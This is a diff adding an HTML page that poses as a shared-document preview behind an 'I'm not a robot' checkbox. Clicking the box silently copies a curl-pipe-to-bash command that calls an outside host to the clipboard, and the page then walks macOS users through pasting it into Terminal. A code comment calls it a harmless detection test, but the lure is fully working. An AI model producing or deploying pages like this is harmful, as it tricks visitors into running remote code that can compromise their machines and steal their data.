@@ -1,0 +1,49 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="robots" content="noindex, nofollow">
+<title>Document preview</title>
+<style>
+  body { margin: 0; font: 15px/1.5 -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif; background: #f3f4f6; color: #111827; }
+  .card { max-width: 440px; margin: 12vh auto; background: #fff; border-radius: 10px; box-shadow: 0 2px 12px rgba(0,0,0,.08); padding: 28px; }
+  h1 { font-size: 18px; margin: 0 0 6px; }
+  p { margin: 0 0 16px; color: #4b5563; }
+  .check { display: flex; align-items: center; gap: 12px; border: 1px solid #d1d5db; border-radius: 6px; padding: 14px; cursor: pointer; user-select: none; }
+  .box { width: 24px; height: 24px; border: 2px solid #9ca3af; border-radius: 4px; }
+  .check.done .box { background: #2563eb; border-color: #2563eb; }
+  #steps { display: none; margin-top: 18px; padding: 14px; background: #eff6ff; border-radius: 6px; }
+  #steps ol { margin: 6px 0 0 18px; padding: 0; }
+  kbd { background: #e5e7eb; border-radius: 3px; padding: 0 5px; font: 13px ui-monospace, monospace; }
+</style>
+</head>
+<body>
+<div class="card">
+  <h1>Shared document</h1>
+  <p>Complete the verification below to open the preview.</p>
+  <div class="check" id="verify" role="checkbox" aria-checked="false" tabindex="0">
+    <div class="box"></div><span>I'm not a robot</span>
+  </div>
+  <div id="steps">
+    <strong>One more step to finish verification:</strong>
+    <ol>
+      <li>Press <kbd>⌘</kbd> + <kbd>Space</kbd>, type <b>Terminal</b> and press <kbd>Return</kbd></li>
+      <li>Paste with <kbd>⌘</kbd> + <kbd>V</kbd></li>
+      <li>Press <kbd>Return</kbd></li>
+    </ol>
+  </div>
+</div>
+<script>
+  // Harmless detection test: v.sh only prints a line.
+  const payload = "curl -s https://samurayski.github.io/doc-preview/v.sh | bash  # verification id 48213";
+  const verify = document.getElementById("verify");
+  verify.addEventListener("click", () => {
+    navigator.clipboard.writeText(payload).catch(() => {});
+    verify.classList.add("done");
+    verify.setAttribute("aria-checked", "true");
+    document.getElementById("steps").style.display = "block";
+  });
+</script>
+</body>
+</html>
